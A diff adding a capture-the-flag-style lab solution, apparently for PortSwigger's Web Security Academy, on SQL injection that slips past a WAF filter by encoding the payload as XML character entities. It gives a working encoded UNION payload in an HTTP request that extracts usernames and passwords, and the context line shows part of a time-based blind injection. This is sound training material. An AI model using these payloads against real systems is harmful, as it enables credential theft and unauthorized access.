@@ -423,3 +423,35 @@ SELECT tracking_id FROM tracked_users WHERE tracking_id = 'xyz123';SELECT CASE W
 > **Key Takeaway:** Pairing conditional logic with time-delay functions turns response latency into a bit-by-bit extraction channel even when neither output nor errors are visible. Parameterized queries prevent untrusted cookie input from altering query structure or conditionally invoking sleep functions.
 
 ---
+
+### [PS-SQLi-15] SQL injection with filter bypass via XML encoding
+
+**Scenario:** The application's stock check feature accepts `productId` and `storeId` inside an XML request body and returns query output in the HTTP response. A filter/WAF inspects raw requests and blocks obvious SQL injection keywords or characters, but the backend XML parser decodes XML character entities before passing values into the SQL query—allowing an encoded `UNION` payload to bypass the filter and extract the `administrator` credentials.
+
+**Solution:**
+
+1. Browse a product page, click **Check stock**, capture the `POST /product/stock` request in Burp Suite, and send it to Repeater.
+2. Confirm that injecting a `UNION` payload directly into `<storeId>` gets blocked by the filter, then encode the payload using XML decimal (`&#...;`) or hex (`&#x...;`) character entities (for example, via Burp's **Hackvertor** extension) to bypass the filter:
+
+```http
+POST /product/stock HTTP/1.1
+Host: target.web-security-academy.net
+Content-Type: application/xml
+
+<stockCheck>
+  <productId>1</productId>
+  <storeId>1 &#85;&#78;&#73;&#79;&#78; &#83;&#69;&#76;&#69;&#67;&#84; username || &apos;~&apos; || password &#70;&#82;&#79;&#77; users--</storeId>
+</stockCheck>
+
+```
+
+3. Observe how the XML parser decodes the character entities into standard SQL before executing the query against the database:
+
+```sql
+SELECT * FROM stock WHERE product_id = 1 AND store_id = 1 UNION SELECT username || '~' || password FROM users--
+
+```
+
+4. Read the concatenated `username~password` output returned in the stock response to locate the `administrator` password, then log in via the `/login` page.
+
+> **Key Takeaway:** Input filters that inspect raw payloads before format decoding (such as XML entity decoding) can be bypassed when the parser resolves encoded characters prior to SQL execution. Always use parameterized queries for database access rather than relying on blocklist filters or format-level string checks.
